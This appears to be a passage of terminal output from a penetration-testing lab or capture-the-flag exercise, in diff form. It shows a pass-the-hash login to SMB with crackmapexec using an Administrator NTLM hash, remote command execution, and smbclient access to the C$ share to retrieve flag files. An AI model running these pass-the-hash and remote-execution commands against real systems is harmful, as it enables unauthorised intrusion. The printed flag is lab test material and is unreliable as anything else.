+10.2.28.132  445  ATTACKDEFENSE  [+] AttackDefense\Administrator e3c61a68f1b89ee6c8ba9507378dc88d (Pwn3d!)
+
+root@attackdefense:~# crackmapexec smb 10.2.28.132 -u Administrator -H "e3c61a68f1b89ee6c8ba9507378dc88d" -x "ipconfig"
+
+[3] (terminal — smbclient with the recovered administrator credentials)
+
+root@INE:~# smbclient //target2.ine.local/C$ -U administrator
+Password for [WORKGROUP\administrator]:
+Try "help" to get a list of possible commands.
+smb: \> ls
+  flag3.txt                          A     34  Sat Nov 14 17:09:54 2026
+  pagefile.sys                      AHS 2013265920  Sat Nov 14 17:07:13 2026
+  PerfLogs                            D        0  Wed May 13 23:28:09 2020
+  Program Files                      DR        0  Sat Nov  7 13:17:23 2020
+  Program Files (x86)                DR        0  Sat Nov  7 13:17:24 2020
+  ProgramData                       DHn        0  Wed Jan  1 13:47:15 2025
+  Recovery                          DHSn        0  Wed Jan  1 13:54:07 2025
+  Shared                              D        0  Tue Dec 31 16:59:14 2024
+  System Volume Information          DHS        0  Sat Nov  7 12:06:43 2020
+  Users                              DR        0  Wed Jan  1 14:00:24 2025
+  Utilities                           D        0  Sat Nov  7 13:19:05 2020
+  Windows                             D        0  Wed Jan  1 13:50:49 2025
+
+                7863807 blocks of size 4096. 3626478 blocks available
+smb: \> exit
+
+root@INE:~# smbclient //target2.ine.local/administrator -U administrator
+Password for [WORKGROUP\administrator]:
+tree connect failed: NT_STATUS_BAD_NETWORK_NAME
+
+root@INE:~# smbclient //target2.ine.local/C$ -U administrator
+Password for [WORKGROUP\administrator]:
+Try "help" to get a list of possible commands.
+smb: \> cd C:
+cd \C:\: NT_STATUS_OBJECT_NAME_INVALID
+smb: \> pwd
+Current directory is \\target2.ine.local\c$\
+smb: \> cd Users/Administrator/Desktop
+smb: \Users\Administrator\Desktop\> ls
+  .                                 DR        0  Sat Nov 14 17:09:54 2026
+  ..                                DR        0  Sat Nov 14 17:09:54 2026
+  desktop.ini                      AHS      282  Wed Jan  1 14:00:35 2025
+  flag4.txt                           A     34  Sat Nov 14 17:09:54 2026
+
+                7863807 blocks of size 4096. 3626478 blocks available
+smb: \Users\Administrator\Desktop\> get flag4.txt
+getting file \Users\Administrator\Desktop\flag4.txt of size 34 as flag4.txt (4.2 KiloBytes/sec) (average 4.2 KiloBytes/sec)
+smb: \Users\Administrator\Desktop\> exit
+
+root@INE:~# cat flag4.txt
+bf0e19c436394ece965cc73f16a195a5
